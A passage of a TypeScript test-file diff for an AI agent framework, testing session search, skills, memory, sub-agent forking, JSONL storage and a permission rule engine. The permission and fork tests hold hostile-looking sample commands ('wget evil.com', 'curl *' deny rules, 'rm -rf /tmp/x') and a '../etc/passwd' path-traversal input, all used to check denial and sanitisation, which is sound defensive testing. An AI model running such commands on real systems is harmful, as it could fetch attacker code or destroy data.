+  if (fs.existsSync(sessionPath(ps2Sid))) fs.rmSync(sessionPath(ps2Sid), { force: true })
+  await new Promise<void>((r) => psServer2.close(() => r()))
+  // (4) TurnAgent（子代理/cron）链路：每轮采样同样触发
+  clearPostSamplingHooks()
+  let agentHookCount = 0
+  registerPostSamplingHook(() => {
+    agentHookCount++
+  })
+  const psAgentServer = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'hi' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => psAgentServer.listen(0, '127.0.0.1', r))
+  const psAgentUrl = `http://127.0.0.1:${(psAgentServer.address() as { port: number }).port}`
+  const psAgent = new TurnAgent({
+    systemPrompt: 'sys',
+    provider: 'openai',
+    base_url: psAgentUrl,
+    api_key: 'mock',
+    model: 'mock-model',
+    temperature: 0,
+    tools: [],
+  })
+  await psAgent.prompt('hello')
+  assert(agentHookCount === 1, 'TurnAgent 单轮采样触发 hook 1 次（agent 链路挂载）')
+  await new Promise<void>((r) => psAgentServer.close(() => r()))
+  clearPostSamplingHooks()
+
+  // [34] T1.5 会话历史全文搜索：零依赖懒加载索引 + 子串匹配 + snippet + 多 turn 覆盖 + REST 端点
+  console.log('\n[34] 会话历史全文搜索')
+  const srDir = path.join(tmpDir, 't15-search')
+  fs.mkdirSync(srDir, { recursive: true })
+  clearSearchIndex()
+  const srSidA = 't15-a'
+  const srSidB = 't15-b'
+  const srSidC = 't15-c'
+  saveMessages(
+    srSidA,
+    [
+      { role: 'user', content: '我要研究量子计算的商业化投资机会' },
+      { role: 'assistant', content: '量子退火 与量子纠错是两条技术路线，quantum 论文 2025 年增长 40%' },
+    ],
+    srDir
+  )
+  saveMessages(srSidB, [{ role: 'user', content: '今天天气不错，适合去公园' }], srDir)
+  // 结构化多 turn 会话：第一轮内容必须可被搜到（全 turns 收集，不能只取最后一条）
+  writeJson(
+    path.join(srDir, `${srSidC}.json`),
+    {
+      id: srSidC,
+      turns: [
+        { n: 1, messages: [{ role: 'user', content: '帮我写个量子计算的入门教程' }, { role: 'assistant', content: '好的，从叠加态讲起' }], completedAt: '2026-01-01T00:00:00.000Z' },
+        { n: 2, messages: [{ role: 'user', content: '顺便看看天气' }], completedAt: '2026-01-02T00:00:00.000Z' },
+      ],
+      activeTurn: null,
+    }
+  )
+  fs.writeFileSync(path.join(srDir, 't15-bad.json'), '{ not json at all', 'utf-8')
+  const srHitsA = searchSessions('量子', 10, srDir)
+  assert(srHitsA.length === 2, `'量子' 命中 2 个会话（A 与 C），实际 ${srHitsA.length}`)
+  assert(!srHitsA.some((h) => h.sessionId === srSidB), '无关会话 B 不命中')
+  assert(srHitsA.every((h) => h.snippet.includes('量子')), 'snippet 含关键词')
+  const srHitC = srHitsA.find((h) => h.sessionId === srSidC)
+  assert(!!(srHitC && srHitC.snippet.includes('入门教程')), '结构化会话命中第一轮内容（全 turns 覆盖）')
+  assert(srHitC?.turnCount === 2, 'turnCount = user 消息总数（2）')
+  const srHitA = srHitsA.find((h) => h.sessionId === srSidA)
+  assert(srHitA?.turnCount === 1 && srHitA?.matchCount === 3, 'A 会话 1 轮、关键词出现 3 次（计算/退火/纠错）')
+  const srUpper = searchSessions('QUANTUM', 10, srDir)
+  assert(srUpper.length === 1 && srUpper[0]?.sessionId === srSidA, '英文大小写不敏感命中')
+  const srOne = searchSessions('量', 10, srDir)
+  assert(srOne.length === 0, '单字符 query 忽略')
+  const srEmpty = searchSessions('   ', 10, srDir)
+  assert(srEmpty.length === 0, '空白 query 返回空')
+  const srNone = searchSessions('绝不存在的关键词xyz', 10, srDir)
+  assert(srNone.length === 0, '无命中返回空')
+  const srLimit = searchSessions('量子', 1, srDir)
+  assert(srLimit.length === 1, 'limit=1 截断')
+  assert(fs.existsSync(path.join(srDir, 't15-bad.json')), '损坏文件存在但不参与索引（搜索未抛错）')
+  // 懒加载索引 mtime 校验：修改文件后无需 clearIndex 即可搜到新内容
+  saveMessages(srSidB, [{ role: 'user', content: '其实量子计算机的室温运行很关键' }], srDir)
+  const srAfterEdit = searchSessions('室温', 10, srDir)
+  assert(srAfterEdit.length === 1 && srAfterEdit[0]?.sessionId === srSidB, '文件变更后 mtime 失效重建索引（懒加载）')
+  // REST 端点（真实目录 + 独特关键词，只命中自建会话）
+  const srRestSid = `t15-rest-${Date.now()}`
+  saveMessages(srRestSid, [{ role: 'user', content: 'ZZZT15KEY 独特的搜索关键词测试' }])
+  const srRest = await dispatch({ method: 'GET', path: '/api/search', query: { q: 'ZZZT15KEY' }, body: null })
+  const srRestD = srRest.data as { results: Array<{ sessionId: string }> }
+  assert(srRestD.results.length === 1 && srRestD.results[0]?.sessionId === srRestSid, 'REST GET /api/search 命中目标会话')
+  const srRestShort = await dispatch({ method: 'GET', path: '/api/search', query: { q: 'Z' }, body: null })
+  assert((srRestShort.data as { results: unknown[] }).results.length === 0, 'REST 单字符 query 返回空')
+  if (fs.existsSync(sessionPath(srRestSid))) fs.rmSync(sessionPath(srRestSid), { force: true })
+  clearSearchIndex()
+
+  // [35] T1.6 技能模型主动调用：SkillTool 注册/过滤/子代理 fork 执行/buildSystemPrompt 摘要注入
+  console.log('\n[35] 技能模型主动调用')
+  const skDir = path.join(tmpDir, 't16-skills')
+  fs.mkdirSync(path.join(skDir, 'writer-skill'), { recursive: true })
+  fs.writeFileSync(
+    path.join(skDir, 'writer-skill', 'SKILL.md'),
+    [
+      '---',
+      'name: writer',
+      'description: 写作助手，输出高质量中文文章',
+      'allowed-tools: [read_file, nonexistent_tool, skill_writer]',
+      '---',
+      '你是写作专家。任务：写一篇 800 字的文章，结构清晰。',
+    ].join('\n'),
+    'utf-8'
+  )
+  syncSkillTools(skDir, true)
+  const skTools = getAllTools().filter((t) => t.category === 'skill')
+  assert(skTools.some((t) => t.name === 'skill_writer'), '技能目录 → 注册 skill_writer 工具')
+  const skWriter = skTools.find((t) => t.name === 'skill_writer')!
+  assert(skWriter.description.includes('写作助手') && !skWriter.description.includes('800 字'), '工具描述只含 frontmatter 摘要，不含正文全文')
+  const skInvalid = skWriter.validateInput ? skWriter.validateInput({}) : 'noop'
+  assert(skInvalid === 'missing task parameter', '缺 task 参数被拒绝')
+  // 缺 LLM 配置 → 明确报错（不静默失败）
+  setSkillLLMConfig(null)
+  const skNoLlm = await skWriter.invoke({ task: '写文章' })
+  assert(skNoLlm.includes('需要 LLM 配置'), '缺 LLM 配置时报错提示')
+  // buildSystemPrompt 只注入摘要，不注入 instructions 全文
+  const skSys = buildSystemPrompt('你好', [{ name: 'writer', description: '写作助手，输出高质量中文文章', instructions: '你是写作专家。任务：写一篇 800 字的文章，结构清晰。', tools: [], triggers: [], model: '' }])
+  assert(skSys.includes('写作助手') && !skSys.includes('800 字'), '系统提示注入技能摘要（全文留给工具调用时按需加载）')
+  assert(skSys.includes('skill_<技能名>'), '系统提示指引调用 skill_ 工具')
+  // mock LLM：校验子代理请求体（systemPrompt 含全文 + T2.4 cache-safe 全量工具透传）
+  const skReqBodies: Array<{ messages: Array<{ role: string; content: string }>; tools?: Array<{ function?: { name: string } }> }> = []
+  const skServer = http.createServer((req, res) => {
+    let body = ''
+    req.on('data', (c) => (body += c))
+    req.on('end', () => {
+      skReqBodies.push(JSON.parse(body || '{}'))
+      res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+      res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: '文章写好了' }, finish_reason: null }] }) + '\n\n')
+      res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+      res.end()
+    })
+  })
+  await new Promise<void>((r) => skServer.listen(0, '127.0.0.1', r))
+  const skUrl = `http://127.0.0.1:${(skServer.address() as { port: number }).port}`
+  setSkillLLMConfig({ provider: 'openai', base_url: skUrl, api_key: 'mock', model: 'gpt-4o' })
+  const skResult = await skWriter.invoke({ task: '帮我写文章' })
+  assert(skResult.includes('[技能「writer」执行完成]') && skResult.includes('文章写好了'), 'skill_writer 调用 → fork 子代理执行并返回结果')
+  assert(skReqBodies.length === 1, '子代理恰好 1 次 LLM 调用')
+  assert(skReqBodies[0]!.messages[0]!.content.includes('800 字'), '子代理 system prompt 含技能 instructions 全文')
+  const skSubTools = (skReqBodies[0]!.tools ?? []).map((t) => t.function?.name)
+  // T2.4 cache-safe：请求体 tools 与主会话装配一致（全量透传，不裁剪），授权改运行时拒绝
+  const skFullTools = getAllTools().map((t) => t.name)
+  assert(skSubTools.includes('read_file') && skSubTools.includes('skill_writer'), 'T2.4 cache-safe：子代理请求体 tools 全量透传（含 skill_* 自身）')
+  assert(
+    skSubTools.length === skFullTools.length && skFullTools.every((n) => skSubTools.includes(n)),
+    'T2.4 cache-safe：请求体工具集与主会话完全一致（保 prompt cache 命中）'
+  )
+  // 目录新增技能 → mtime 失效懒重建（临时目录需显式 sync 入口，与 registry 默认目录机制一致）
+  fs.mkdirSync(path.join(skDir, 'coder-skill'), { recursive: true })
+  fs.writeFileSync(
+    path.join(skDir, 'coder-skill', 'SKILL.md'),
+    ['---', 'name: coder', 'description: 代码生成器', 'allowed-tools: [bash]', '---', '你是代码专家。'].join('\n'),
+    'utf-8'
+  )
+  syncSkillTools(skDir)
+  const skTools2 = getAllTools().filter((t) => t.category === 'skill').map((t) => t.name)
+  assert(skTools2.includes('skill_writer') && skTools2.includes('skill_coder'), '新增技能目录 → 懒同步注册 skill_coder')
+  await new Promise<void>((r) => skServer.close(() => r()))
+  // 恢复：删除临时技能目录并强制重建 → 测试技能卸载（不残留进程内注册表）
+  fs.rmSync(skDir, { recursive: true, force: true })
+  syncSkillTools(skDir, true)
+  assert(!getAllTools().some((t) => t.category === 'skill' && (t.name === 'skill_writer' || t.name === 'skill_coder')), '恢复真实技能目录后测试技能卸载')
+
+  // [36] T2.1 文件式持久记忆 + 选择性召回：memdir 存储/上限/工具/LLM 召回/streamChat 注入
+  console.log('\n[36] 文件式持久记忆与选择性召回')
+  const mdDir = path.join(tmpDir, 't21-memdir')
+  fs.mkdirSync(mdDir, { recursive: true })
+  setMemdirDir(mdDir)
+  const mdF1 = addMemory('用户偏好：简洁回答', '用户要求所有回答保持简洁，不要长篇大论。', ['pref', 'style'])
+  assert(/^m\d+\.md$/.test(mdF1) && fs.existsSync(path.join(mdDir, mdF1)), 'addMemory 写入单文件记忆')
+  const mdIdx1 = readIndexLines()
+  assert(mdIdx1.length === 1 && mdIdx1[0].includes('[用户偏好：简洁回答]') && mdIdx1[0].includes('m1.md'), '索引行格式正确')
+  addMemory('项目决策：零依赖', 'MOE 项目坚持零运行时依赖，全部手写实现。', ['arch'])
+  assert(readIndexLines().length === 2, '第二条记忆追加索引')
+  assert(listMemories().includes('项目决策：零依赖'), 'listMemories 返回清单')
+  // 删除：按标题与按文件名（须在批量写入之前，避免被 200 行上限挤出索引）
+  assert(deleteMemory('用户偏好：简洁回答') === true, '按标题删除记忆')
+  assert(deleteMemory('m2.md') === true, '按文件名删除记忆')
+  assert(deleteMemory('不存在') === false, '删除不存在的记忆返回 false')
+  assert(!readMemoryText('m1.md') && !readMemoryText('../etc/passwd'), '删除后读不到；路径穿越文件名被净化')
+  // 200 行上限：第 201 条挤掉最旧的
+  for (let i = 0; i < 200; i++) addMemory(`批量记忆 ${i}`, `第 ${i} 条内容`)
+  const mdIdxMany = readIndexLines()
+  assert(mdIdxMany.length === 200, '索引 200 行上限（超限裁最旧）')
+  assert(mdIdxMany.every((l) => l.includes('批量记忆')), '最旧记忆被挤出（200 行上限）')
+  // 25KB 上限：长内容把索引压到 ≤25KB（m1/m2 已删 → 批量编号从 m1 重来 → 大记忆为 m201）
+  const mdBig = addMemory('大记忆', 'X'.repeat(30000))
+  assert(mdBig === 'm201.md', '大记忆仍写入独立文件（编号递增）')
+  const idxText = fs.readFileSync(path.join(mdDir, 'MEMORY.md'), 'utf-8')
+  assert(Buffer.byteLength(idxText, 'utf-8') <= 25 * 1024, '索引 ≤25KB 上限')
+  // 工具层：remember/forget/memories 经注册表可调
+  const mdR1 = String(await registryExec({ name: 'remember', args: { title: '工具记忆', content: '通过工具写入', tags: ['t'] } }))
+  assert(mdR1.includes('已保存到记忆库'), 'remember 工具写记忆')
+  const mdL1 = String(await registryExec({ name: 'memories', args: {} }))
+  assert(mdL1.includes('工具记忆'), 'memories 工具列清单')
+  const mdF2 = String(await registryExec({ name: 'forget', args: { title: '工具记忆' } }))
+  assert(mdF2.includes('已删除记忆'), 'forget 工具删记忆')
+  // 召回：LLM 选择（mock server 返回文件名数组）；先写入召回目标（m1/m2 已被删除）
+  const mdTarget = addMemory('召回目标', '用户要求所有回答保持简洁，不要长篇大论。', ['pref'])
+  const mdBodies: string[] = []
+  const mdServer = http.createServer((req, res) => {
+    let body = ''
+    req.on('data', (c) => (body += c))
+    req.on('end', () => {
+      mdBodies.push(body)
+      res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+      res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: `["${mdTarget}"]` }, finish_reason: null }] }) + '\n\n')
+      res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+      res.end()
+    })
+  })
+  await new Promise<void>((r) => mdServer.listen(0, '127.0.0.1', r))
+  const mdUrl = `http://127.0.0.1:${(mdServer.address() as { port: number }).port}`
+  const mdRecall = await recallMemories('简洁回答', { provider: 'openai', base_url: mdUrl, api_key: 'k', model: 'gpt-4o' })
+  assert(mdRecall.length === 1 && mdRecall[0] === mdTarget, 'LLM 召回选中目标记忆')
+  assert(mdBodies[0].includes('记忆检索器') && !mdBodies[0].includes('system'), '召回请求：检索器 prompt，无 system 注入（不递归）')
+  const mdInj = buildMemoryInjection([mdTarget])
+  assert(mdInj.includes('用户要求所有回答保持简洁'), '召回注入拼接记忆全文')
+  // 召回失败降级：非 JSON 响应 → 空数组（不抛错）
+  const mdServerBad = http.createServer((_req, res) => {
+    res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: { content: 'sorry' }, finish_reason: null }] }) + '\n\n')
+    res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+    res.end()
+  })
+  await new Promise<void>((r) => mdServerBad.listen(0, '127.0.0.1', r))
+  const mdBadUrl = `http://127.0.0.1:${(mdServerBad.address() as { port: number }).port}`
+  const mdRecallBad = await recallMemories('x', { provider: 'openai', base_url: mdBadUrl, api_key: 'k', model: 'gpt-4o' })
+  assert(mdRecallBad.length === 0, '召回响应非 JSON → 降级为空数组（不阻塞）')
+  await new Promise<void>((r) => mdServerBad.close(() => r()))
+  // streamChat 集成：summary 模式 system 含召回记忆；basic 模式不召回
+  const mdEcho = (choiceBody: string) =>
+    http.createServer((req, res) => {
+      let body = ''
+      req.on('data', (c) => (body += c))
+      req.on('end', () => {
+        mdBodies.push(body)
+        const q = JSON.parse(body)
+        const isRecall = String(q.messages?.[0]?.content || '').includes('记忆检索器')
+        const payload = isRecall
+          ? { choices: [{ index: 0, delta: { content: choiceBody }, finish_reason: null }] }
+          : { choices: [{ index: 0, delta: { content: '回答完毕' }, finish_reason: null }] }
+        res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+        res.write('data: ' + JSON.stringify(payload) + '\n\n')
+        res.write('data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\n\n')
+        res.end()
+      })
+    })
+  const mdSrvA = mdEcho(`["${mdTarget}"]`)
+  await new Promise<void>((r) => mdSrvA.listen(0, '127.0.0.1', r))
+  const mdUrlA = `http://127.0.0.1:${(mdSrvA.address() as { port: number }).port}`
+  const mdSidA = 't21-summary-' + Date.now()
+  for await (const _evt of streamChat('集成测试问题', mdSidA, buildChatConfig({ provider: 'openai', base_url: mdUrlA, api_key: 'k', model: 'gpt-4o', memory_mode: 'summary' }), new AbortController().signal)) {
+    /* 消费 */
+  }
+  const mdSysA = mdBodies[mdBodies.length - 1]
+  assert(mdSysA.includes('## 记忆库（自动召回）') && mdSysA.includes('用户要求所有回答保持简洁'), 'summary 模式：system 注入召回记忆全文')
+  const mdSrvB = mdEcho(`["${mdTarget}"]`)
+  await new Promise<void>((r) => mdSrvB.listen(0, '127.0.0.1', r))
+  const mdUrlB = `http://127.0.0.1:${(mdSrvB.address() as { port: number }).port}`
+  const mdSidB = 't21-basic-' + Date.now()
+  for await (const _evt of streamChat('集成测试问题2', mdSidB, buildChatConfig({ provider: 'openai', base_url: mdUrlB, api_key: 'k', model: 'gpt-4o', memory_mode: 'basic' }), new AbortController().signal)) {
+    /* 消费 */
+  }
+  const mdSysB = mdBodies[mdBodies.length - 1]
+  assert(!mdSysB.includes('## 记忆库（自动召回）'), 'basic 模式：不触发召回注入')
+  for (const s of [mdServer, mdSrvA, mdSrvB]) await new Promise<void>((r) => s.close(() => r()))
+  if (fs.existsSync(sessionPath(mdSidA))) fs.rmSync(sessionPath(mdSidA), { force: true })
+  if (fs.existsSync(sessionPath(mdSidB))) fs.rmSync(sessionPath(mdSidB), { force: true })
+  setMemdirDir(null)
+
+  // [37] T2.3 权限规则引擎：denialTracking 自动降级 + 三桶排序 + ruleContent/source 持久化
+  console.log('\n[37] 权限规则引擎')
+  const pmPath2 = path.join(permWsDir, 'permissions2.json')
+  const pm2 = new PermissionManager(permOpts({ rulesPath: pmPath2 }))
+  const pmBash = permTools({ name: 'bash' })
+  // denialTracking：连续 3 次拒绝同一 pattern → 自动写 deny 规则
+  assert(pm2.trackDenialByPattern('bash', 'curl *') === false, '第 1 次拒绝：计数未达阈值')
+  assert(pm2.getDenialCount('bash', 'curl *') === 1, '拒绝计数=1')
+  assert(pm2.trackDenialByPattern('bash', 'curl *') === false, '第 2 次拒绝：仍未达阈值')
+  assert(pm2.trackDenialByPattern('bash', 'curl *') === true, '第 3 次拒绝：生成自动 deny 规则')
+  const autoDeny = pm2.getRules().find((r) => r.pattern === 'curl *')
+  assert(!!autoDeny && autoDeny.decision === 'deny' && autoDeny.source === 'auto-deny', '自动 deny 规则（source=auto-deny）')
+  assert(!!(autoDeny && autoDeny.ruleContent?.includes('连续拒绝')), 'ruleContent 记录降级原因')
+  assert(pm2.getDenialCount('bash', 'curl *') === 0, '生成规则后计数清零')
+  assert(pm2.decide(pmBash, { command: 'curl example.com' }, 'default', wsDir).decision === 'deny', '规则生成后同模式直接 deny 不再弹窗')
+  // 已存在 deny 规则时不重复写
+  const rulesBefore = pm2.getRules().length
+  assert(pm2.trackDenialByPattern('bash', 'curl *') === true, '已有 deny 规则仍返回 true（降级成功）')
+  assert(pm2.getRules().length === rulesBefore, '不重复写入规则')
+  // 连续中断：拒绝 1 次 → 放行 → 再拒绝 2 次 → 不生成规则
+  assert(pm2.trackDenialByPattern('bash', 'npm install *') === false, '新 pattern 第 1 次拒绝')
+  pm2.trackApprovalByPattern('bash', 'npm install *')
+  assert(pm2.getDenialCount('bash', 'npm install *') === 0, '放行中断连续计数')
+  assert(pm2.trackDenialByPattern('bash', 'npm install *') === false, '中断后重新计数（1/3）')
+  assert(pm2.trackDenialByPattern('bash', 'npm install *') === false, '中断后第 2 次拒绝（2/3）仍不生成')
+  assert(!pm2.getRules().some((r) => r.pattern === 'npm install *'), '未达连续 3 次 → 无自动规则')
+  // 三桶排序：同一 tool+pattern 存在 allow 与 deny 时 deny 桶压过 allow
+  pm2.rememberRule('bash', 'git push*', 'allow', 'git push', '手动放行推送')
+  const gitPushRule = pm2.getRules().find((r) => r.pattern === 'git push*')
+  assert(gitPushRule?.ruleContent === '手动放行推送' && gitPushRule?.source === 'manual', 'rememberRule 持久化 ruleContent 与 source')
+  assert(pm2.decide(pmBash, { command: 'git push origin main' }, 'default', wsDir).decision === 'allow', '仅 allow 规则时放行')
+  pm2.trackDenialByPattern('bash', 'git push*')
+  pm2.trackDenialByPattern('bash', 'git push*')
+  pm2.trackDenialByPattern('bash', 'git push*')
+  assert(pm2.decide(pmBash, { command: 'git push origin main' }, 'default', wsDir).decision === 'deny', 'allow+deny 并存 → deny 桶优先')
+  // respond 全链路：弹窗拒绝 3 次 → 自动规则（经 pending 注册路径）
+  const pm3 = new PermissionManager(permOpts({ rulesPath: pmPath2 + 'b' }))
+  const pm3Hook = createPermissionHook(pm3, { mode: 'default', tools: [pmBash], workspace: wsDir, onRequest: () => {} })
+  let pm3AutoRule = false
+  for (let i = 0; i < 3; i++) {
+    const before = pm3.getRules().length
+    const reqId = `pm3-req-${i}`
+    // 顺序必须：先登记请求上下文（tool/pattern），再 wait——wait 会把 pendingCtx 读入 pending entry
+    pm3.registerRequest(reqId, 'bash', { command: 'wget evil.com' })
+    const pending = pm3.wait(reqId)
+    void pm3Hook({ toolCall: { id: `c${i}`, name: 'bash', args: { command: 'wget evil.com' } }, messages: [] })
+    pm3.respond(reqId, false, false)
+    const r = await pending
+    assert(r === 'deny', `第 ${i + 1} 次用户拒绝返回 deny`)
+    if (pm3.getRules().length > before) pm3AutoRule = true
+  }
+  assert(pm3AutoRule, '弹窗路径连续拒绝 3 次也生成自动规则')
+  assert(pm3.decide(pmBash, { command: 'wget evil.com' }, 'default', wsDir).decision === 'deny', '弹窗路径降级后直接 deny')
+  // REST：GET /api/permissions 返回规则（含 source/ruleContent）
+  const pmRest = await dispatch({ method: 'GET', path: '/api/permissions', query: {}, body: null })
+  const pmRestD = pmRest.data as { rules: Array<{ tool: string; source?: string }> }
+  assert(Array.isArray(pmRestD.rules), 'REST 返回规则数组')
+  assert(pmRestD.rules.every((r) => typeof r.tool === 'string'), '规则含 tool 字段')
+
+  // [38] T2.4 Forked Agent 统一底座：runForkedAgent cache-safe 全量透传 + 运行时拒绝
+  console.log('\n[38] Forked Agent 统一底座')
+  const fkBodies: Array<{ messages: Array<{ role: string; content: string }>; tools?: Array<{ function?: { name: string } }> }> = []
+  const fkQueue: string[] = []
+  const fkServer = http.createServer((req, res) => {
+    let body = ''
+    req.on('data', (c) => (body += c))
+    req.on('end', () => {
+      fkBodies.push(JSON.parse(body || '{}'))
+      const next = fkQueue.shift()
+      res.writeHead(200, { 'Content-Type': 'text/event-stream' })
+      res.write(next || '')
+      res.end()
+    })
+  })
+  await new Promise<void>((r) => fkServer.listen(0, '127.0.0.1', r))
+  const fkUrl = `http://127.0.0.1:${(fkServer.address() as { port: number }).port}`
+  const fkFakeTools: ToolDef[] = [
+    { name: 'read_file', description: 'r', parameters: {}, concurrent: true, invoke: (a) => `CONTENT-OF-${String((a as { path?: string }).path)}` },
+    { name: 'bash', description: 'b', parameters: {}, invoke: (a) => `EXEC:${String((a as { command?: string }).command)}` },
+  ]
+  const fkLlm = { provider: 'openai', base_url: fkUrl, api_key: 'mock', model: 'fk-model', temperature: 0 }
+  // cache-safe：请求体 tools 与传入集一致（不裁剪），systemPrompt 注入
+  fkQueue.push(finalResp('FORK-DONE'))
+  const fkMsgs = await runForkedAgent({ systemPrompt: '你是执行子代理', llm: fkLlm, tools: fkFakeTools }, '完成任务')
+  assert(fkBodies.length === 1 && fkBodies[0]!.messages[0]!.content === '你是执行子代理', 'runForkedAgent systemPrompt 注入')
+  const fkTools = (fkBodies[0]!.tools ?? []).map((t) => t.function?.name)
+  assert(fkTools.length === 2 && fkTools.includes('read_file') && fkTools.includes('bash'), 'tools 全量透传（不裁剪）')
+  assert((fkMsgs[fkMsgs.length - 1] as { content?: string }).content === 'FORK-DONE', '返回消息含子代理结论')
+  // 白名单运行时拒绝：allowedToolNames 之外的调用 → deny 结果注入消息流
+  fkQueue.push(toolCallResp('f1', 'bash', { command: 'ls' }), finalResp('AFTER-DENY'))
+  const fkDenied = await runForkedAgent(
+    { systemPrompt: 's', llm: fkLlm, tools: fkFakeTools, allowedToolNames: ['read_file'] },
+    'do it'
+  )
+  const fkDenyMsg = fkDenied.find((m) => m.role === 'tool')
+  assert(!!fkDenyMsg && String(fkDenyMsg.content).includes('not in allowed list'), '白名单外工具运行时拒绝（不裁剪 schema）')
+  assert((fkDenied[fkDenied.length - 1] as { content?: string }).content === 'AFTER-DENY', '拒绝后子代理可正常完成')
+  // 前缀拒绝：skill_* 防递归
+  fkQueue.push(toolCallResp('f2', 'skill_writer', { task: 'x' }), finalResp('SKILL-BLOCKED'))
+  const fkSkillDeny = await runForkedAgent(
+    { systemPrompt: 's', llm: fkLlm, tools: [...fkFakeTools, { name: 'skill_writer', description: 'w', parameters: {}, invoke: () => 'W' }], excludedToolPrefixes: ['skill_'] },
+    'do it'
+  )
+  assert(fkSkillDeny.some((m) => m.role === 'tool' && String(m.content).includes('forbidden')), 'skill_* 前缀运行时拒绝（防递归 fork）')
+  // 危险命令 fail-closed（fork 底座内置）
+  fkQueue.push(toolCallResp('f3', 'bash', { command: 'rm -rf /tmp/x' }), finalResp('SAFE-DONE'))
+  const fkDanger = await runForkedAgent({ systemPrompt: 's', llm: fkLlm, tools: fkFakeTools }, 'clean tmp')
+  assert(fkDanger.some((m) => m.role === 'tool' && String(m.content).includes('dangerous command')), 'fork 底座内置危险命令拒绝')
+  await new Promise<void>((r) => fkServer.close(() => r()))
+
+  // [39] T2.5 JSONL 会话存储：append-only 事件 + 重放 + 双格式兼容 + 懒加载元数据
+  console.log('\n[39] JSONL 会话存储')
+  const jlDir = fs.mkdtempSync(path.join(os.tmpdir(), 'moe-jsonl-'))
+  const jlSid = 'jsonl-s1'
+  const jlog = (content: string): import('./types').TurnMessage => ({ role: 'user', content })
+  // 新会话写入 .jsonl（append-only 事件行）
+  saveActiveTurn(jlSid, 1, [jlog('q1')], jlDir)
+  const jlPath = sessionPath(jlSid, jlDir)
+  assert(fs.existsSync(jlPath) && jlPath.endsWith('.jsonl'), '新会话写入 <id>.jsonl')
+  const jlLines1 = fs.readFileSync(jlPath, 'utf-8').trim().split('\n')
+  assert(jlLines1.length === 2 && jlLines1[0].includes('"t":"meta"') && jlLines1[1].includes('"t":"active"'), 'meta 首行 + active 事件追加')
+  // 追加不重写：active → turn → summary → usage 四行事件
+  saveTurn(jlSid, 1, [jlog('q1'), { role: 'assistant', content: 'a1' }], [], jlDir)
+  saveSummary(jlSid, '## Goal\nj', jlDir)
+  saveSessionUsage(jlSid, { sessionId: jlSid, model: 'm', requests: 2, inputTokens: 10, outputTokens: 5, cacheReadTokens: 0, cacheWriteTokens: 0, costUsd: 0.001, updatedAt: new Date().toISOString() }, jlDir)
+  const jlLines2 = fs.readFileSync(jlPath, 'utf-8').trim().split('\n')
+  assert(jlLines2.length === 5, 'append-only：逐事件追加不重写（5 行 = meta+active+turn+summary+usage）')
+  // 重放还原
+  const jlF = readSessionFile(jlSid, jlDir)
+  assert(jlF.turns.length === 1 && jlF.turns[0].messages.length === 2 && jlF.turns[0].n === 1, '重放：turn 完成落盘')
+  assert(jlF.activeTurn === null, '重放：turn 事件清除 activeTurn')
+  assert(!!(jlF.summary?.text.includes('## Goal') && jlF.usage?.requests === 2 && jlF.usage.sessionId === jlSid), '重放：summary + usage（含 sessionId 防串号）')
+  // 崩溃现场：active 事件后无 turn 事件 → resumeAvailable
+  saveActiveTurn(jlSid, 2, [jlog('q2')], jlDir)
+  const jlRes = getResumeStatus(jlSid, jlDir)
+  assert(jlRes.resumeAvailable && jlRes.lastMessage?.content === 'q2' && jlRes.turnN === 2, '崩溃遗留：active 事件重放为现场')
+  // clearActiveTurn：空 active 事件 = 清除
+  clearActiveTurn(jlSid, jlDir)
+  assert(getResumeStatus(jlSid, jlDir).resumeAvailable === false, '空 active 事件清除恢复点')
+  // 懒加载元数据：小文件精确 + lastMessage 正确
+  const jlMeta = readSessionMeta(jlSid, jlDir)
+  assert(jlMeta.exists && jlMeta.turnCount === 1 && !jlMeta.turnCountApprox, 'readSessionMeta：尾部统计 turnCount')
+  assert(jlMeta.lastMessage?.content === 'a1' && jlMeta.usage?.requests === 2, 'readSessionMeta：lastMessage + usage')
+  // 大文件懒加载：>512KB 时 approximate + 尾部块内统计
+  const jlBigSid = 'jsonl-big'
+  saveTurn(jlBigSid, 1, [{ role: 'user', content: 'x'.repeat(600 * 1024) }], [], jlDir)
+  const jlBigMeta = readSessionMeta(jlBigSid, jlDir)
+  assert(jlBigMeta.exists && jlBigMeta.turnCountApprox === true, '大文件元数据：approximate 标记（不全量读）')
+  // 双格式兼容：旧 .json 结构化文件仍可读
+  const jlLegacyJson = path.join(jlDir, 'legacy-struct.json')
+  fs.writeFileSync(
+    jlLegacyJson,
+    JSON.stringify({ id: 'legacy-struct', turns: [{ n: 1, messages: [{ role: 'user', content: 'old-struct' }], toolResults: [], completedAt: '2024-01-01' }], activeTurn: null, summary: { text: 's', at: '2024-01-01' }, usage: null }),
+    'utf-8'
+  )
+  const jlLegacyF = readSessionFile('legacy-struct', jlDir)
+  assert(jlLegacyF.turns.length === 1 && jlLegacyF.turns[0].messages[0]?.content === 'old-struct', '旧 .json 结构化文件兼容读取')
+  // 搜索命中 JSONL 会话（saveMessages → .jsonl + searchSessions 重放索引）
+  const jlSearchSid = 'jsonl-search'
+  saveMessages(jlSearchSid, [{ role: 'user', content: 'JSONL 独特的检索关键词 K3Y' }, { role: 'assistant', content: 'ok' }], jlDir)
+  const jlHit = searchSessions('K3Y', 10, jlDir)
+  assert(jlHit.length === 1 && jlHit[0].sessionId === jlSearchSid, '全文搜索索引 JSONL 会话')
+  // 损坏行防御：手写一条损坏 JSON 行不炸重放
+  fs.appendFileSync(jlPath, '{broken json line\n', 'utf-8')
